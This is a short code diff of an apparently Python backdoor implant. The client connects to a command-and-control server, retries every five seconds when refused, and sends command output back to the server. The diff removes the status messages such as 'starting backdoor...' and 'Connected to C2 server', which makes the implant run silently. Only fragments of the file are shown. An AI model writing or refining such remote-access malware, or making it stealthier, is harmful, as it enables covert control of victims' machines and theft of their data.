@@ -33,10 +33,8 @@ def server(server_ip, server_port):
     while True:
         try:
             socket_connection.connect((server_ip, server_port))
-            print("Connected to C2 server")
             break
         except ConnectionRefusedError:
-            print("error: Connection refused, retrying in 5 seconds...")
             time.sleep(5)  # Wait and retry
 
 
@@ -51,7 +49,6 @@ def run():
             send(combined_output)
 
 
-print("starting backdoor...")
 server(C2_SERVER_IP, C2_SERVER_PORT)
 run()
 
